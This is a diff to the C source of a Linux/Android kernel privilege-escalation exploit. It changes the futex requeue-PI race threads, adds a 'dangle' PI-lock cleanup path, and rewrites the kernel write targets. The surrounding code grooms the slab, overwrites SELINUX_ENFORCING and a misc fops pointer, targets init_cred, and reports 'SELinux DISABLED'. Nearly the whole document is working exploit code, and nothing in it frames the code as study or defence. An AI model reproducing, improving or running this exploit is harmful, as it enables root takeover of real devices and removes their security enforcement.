@@ -94,8 +94,7 @@ static int select_offsets(void) {
       if (active_offsets->kernel_phys_load) {
         p0_kernel_phys_load = active_offsets->kernel_phys_load;
       }
-      pr_info("init_cred image=%016zx alias=%016zx\n",
-              (size_t)g_init_cred_image, (size_t)data_addr(g_init_cred_image));
+      pr_info("init_cred image=%016zx\n", (size_t)g_init_cred_image);
       return 0;
     }
   }
@@ -136,13 +135,29 @@ atomic_int consumer_success;
 atomic_int main_route_delay_usec;
 atomic_int pipe_prepare_request;
 atomic_int pipe_prepare_done;
+atomic_int dangle_go;
+atomic_int dangle_done;
 int memfd_leak;
+
+typedef struct {
+  uint32_t wait;
+  uint32_t pi_target;
+  uint32_t pi_chain;
+  uint32_t dangle;
+} route_words_t;
+#define MAX_ROUTE_SETS 64
+static route_words_t route_sets[MAX_ROUTE_SETS];
+static int route_set_count;
+static route_words_t *route_w;
+static pthread_t main_waiter_th;
+static pthread_t main_consumer_th;
 
 void *waiter_thread(void *arg __attribute__((unused))) {
   disable_rseq_for_thread();
+  route_words_t *rw = route_w;
   int tid = (int)syscall(SYS_gettid);
   atomic_store(&waiter_tid, tid);
-  if (futex_op(&f_pi_chain, FUTEX_LOCK_PI, 0, NULL, NULL, 0) != 0)
+  if (futex_op(&rw->pi_chain, FUTEX_LOCK_PI, 0, NULL, NULL, 0) != 0)
     pr_error("waiter lock chain errno=%d\n", errno);
   atomic_store(&waiter_ready, 1);
   while (!atomic_load(&owner_started)) usleep(1000);
@@ -150,21 +165,37 @@ void *waiter_thread(void *arg __attribute__((unused))) {
   SYSCHK(clock_gettime(CLOCK_MONOTONIC, &timeout));
   timeout.tv_sec += ROUTE_WAIT_SECONDS;
   atomic_store(&waiter_waiting, 1);
-  futex_op(&f_wait, FUTEX_WAIT_REQUEUE_PI, 0, &timeout, &f_pi_target, 0);
+  futex_op(&rw->wait, FUTEX_WAIT_REQUEUE_PI, 0, &timeout, &rw->pi_target, 0);
   do_pselect_fake_lock_route();
   atomic_store(&route_done, 1);
-  futex_op(&f_pi_chain, FUTEX_UNLOCK_PI, 0, NULL, NULL, 0);
+  futex_op(&rw->pi_chain, FUTEX_UNLOCK_PI, 0, NULL, NULL, 0);
   while (!atomic_load(&owner_chain_done)) usleep(1000);
+  while (!atomic_load(&dangle_go)) usleep(1000);
+  struct timespec dts;
+  SYSCHK(clock_gettime(CLOCK_REALTIME, &dts));
+  dts.tv_nsec += 100000000L;
+  if (dts.tv_nsec >= 1000000000L) {
+    dts.tv_sec++;
+    dts.tv_nsec -= 1000000000L;
+  }
+  errno = 0;
+  long dr = futex_op(&rw->dangle, FUTEX_LOCK_PI, 0, &dts, NULL, 0);
+  pr_info("waiter dangle cleanup ret=%ld errno=%d\n", dr, errno);
+  if (dr == 0) {
+    futex_op(&rw->dangle, FUTEX_UNLOCK_PI, 0, NULL, NULL, 0);
+  }
+  atomic_store(&dangle_done, 1);
   return NULL;
 }
 
 void *owner_thread(void *arg __attribute__((unused))) {
   disable_rseq_for_thread();
-  long lock_target = futex_op(&f_pi_target, FUTEX_LOCK_PI, 0, NULL, NULL, 0);
+  route_words_t *rw = route_w;
+  long lock_target = futex_op(&rw->pi_target, FUTEX_LOCK_PI, 0, NULL, NULL, 0);
   if (lock_target != 0) pr_error("owner lock target errno=%d\n", errno);
   while (!atomic_load(&waiter_ready)) usleep(1000);
   atomic_store(&owner_started, 1);
-  futex_op(&f_pi_chain, FUTEX_LOCK_PI, 0, NULL, NULL, 0);
+  futex_op(&rw->pi_chain, FUTEX_LOCK_PI, 0, NULL, NULL, 0);
   atomic_store(&owner_chain_done, 1);
   for (;;) sleep(1);
 }
@@ -172,6 +203,7 @@ void *owner_thread(void *arg __attribute__((unused))) {
 void *consumer_thread(void *arg __attribute__((unused))) {
   disable_rseq_for_thread();
   pin_to_core(CONSUMER_CORE);
+  route_words_t *rw = route_w;
   int seen = 0;
   while (!atomic_load(&punch_consume_stop)) {
     int seq = atomic_load(&punch_consume_go);
@@ -194,9 +226,9 @@ void *consumer_thread(void *arg __attribute__((unused))) {
         long sched_ret = sched_setattr_tid(tid, PSELECT_CONSUMER_NICE);
         if (sched_ret != 0) {
           struct timespec ft = {.tv_sec = 0, .tv_nsec = 50000000};
-          long fret = futex_op(&f_pi_target, FUTEX_LOCK_PI, 0, &ft, NULL, 0);
+          long fret = futex_op(&rw->pi_target, FUTEX_LOCK_PI, 0, &ft, NULL, 0);
           if (fret == 0) {
-            futex_op(&f_pi_target, FUTEX_UNLOCK_PI, 0, NULL, NULL, 0);
+            futex_op(&rw->pi_target, FUTEX_UNLOCK_PI, 0, NULL, NULL, 0);
             sched_ret = 0;
           }
         }
@@ -213,7 +245,12 @@ void *consumer_thread(void *arg __attribute__((unused))) {
 }
 
 void reset_main_route_state(void) {
-  f_wait = 0; f_pi_target = 0; f_pi_chain = 0;
+  if (route_set_count >= MAX_ROUTE_SETS) {
+    pr_error("route word sets exhausted\n");
+    route_set_count = 0;
+  }
+  route_w = &route_sets[route_set_count++];
+  memset(route_w, 0, sizeof(*route_w));
   atomic_store(&waiter_ready, 0); atomic_store(&waiter_waiting, 0);
   atomic_store(&owner_started, 0); atomic_store(&owner_chain_done, 0);
   atomic_store(&route_done, 0); atomic_store(&waiter_tid, 0);
@@ -221,21 +258,36 @@ void reset_main_route_state(void) {
   atomic_store(&consumer_calls, 0); atomic_store(&consumer_success, 0);
   atomic_store(&main_route_delay_usec, PSELECT_ENTER_DELAY_USEC);
   atomic_store(&pipe_prepare_request, 0); atomic_store(&pipe_prepare_done, 0);
+  atomic_store(&dangle_go, 0); atomic_store(&dangle_done, 0);
   cfi_last_step = 0; cfi_last_errno = 0;
 }
 
 void run_main_route_threads(void) {
   reset_main_route_state();
-  pthread_t waiter, owner, consumer;
-  SYSCHK(pthread_create(&waiter, NULL, waiter_thread, NULL));
+  pthread_t owner;
+  SYSCHK(pthread_create(&main_waiter_th, NULL, waiter_thread, NULL));
   SYSCHK(pthread_create(&owner, NULL, owner_thread, NULL));
-  SYSCHK(pthread_create(&consumer, NULL, consumer_thread, NULL));
+  SYSCHK(pthread_create(&main_consumer_th, NULL, consumer_thread, NULL));
   while (!atomic_load(&waiter_waiting) || !atomic_load(&owner_started))
     usleep(1000);
   usleep(50000);
   errno = 0;
-  futex_op(&f_wait, FUTEX_CMP_REQUEUE_PI, 1, (void *)1, &f_pi_target, 0);
+  futex_op(&route_w->wait, FUTEX_CMP_REQUEUE_PI, 1, (void *)1,
+           &route_w->pi_target, 0);
   while (!atomic_load(&route_done)) usleep(5000);
+
+  long dl = futex_op(&route_w->dangle, FUTEX_LOCK_PI, 0, NULL, NULL, 0);
+  if (dl != 0) {
+    pr_warning("main dangle lock errno=%d\n", errno);
+  }
+  atomic_store(&dangle_go, 1);
+  for (int i = 0; i < 3000 && !atomic_load(&dangle_done); i++) usleep(1000);
+  if (dl == 0) {
+    futex_op(&route_w->dangle, FUTEX_UNLOCK_PI, 0, NULL, NULL, 0);
+  }
+  atomic_store(&punch_consume_stop, 1);
+  pthread_join(main_consumer_th, NULL);
+  pthread_join(main_waiter_th, NULL);
 }
 
 static int do_one_write(uintptr_t target, const char *desc, int mode) {
@@ -499,7 +551,7 @@ int run_exploit(int argc, char **argv) {
     pr_info("UMH path: fops redirect (mode=4)...\n");
     slab_drain();
     TIMER("pre-UMH drain");
-    do_one_write(data_addr(ASHMEM_MISC_FOPS), "fops redirect", 4);
+    do_one_write(ASHMEM_MISC_FOPS, "fops redirect", 4);
     TIMER("fops redirect done");
     selinux_ok = check_selinux_off();
   }
@@ -510,7 +562,7 @@ int run_exploit(int argc, char **argv) {
     TIMER("pre-W1 drain");
     for (int att = 1; att <= 5 && !selinux_ok; att++) {
       pr_info("Write 1 attempt %d/5\n", att);
-      do_one_write(data_addr(SELINUX_ENFORCING), "W1: SELinux", 1);
+      do_one_write(SELINUX_ENFORCING, "W1: SELinux", 1);
       usleep(100000);
       if (check_selinux_off()) { pr_success("SELinux DISABLED\n"); selinux_ok = 1; }
     }
@@ -688,7 +740,7 @@ static int run_write1_only(void) {
   for (int att = 1; att <= 20; att++) {
     slab_drain();
     pr_info("Write 1 attempt %d/20\n", att);
-    do_one_write(data_addr(SELINUX_ENFORCING), "W1: SELinux", 1);
+    do_one_write(SELINUX_ENFORCING, "W1: SELinux", 1);
     usleep(100000);
     if (check_selinux_off()) {
       pr_success("SELinux DISABLED\n");
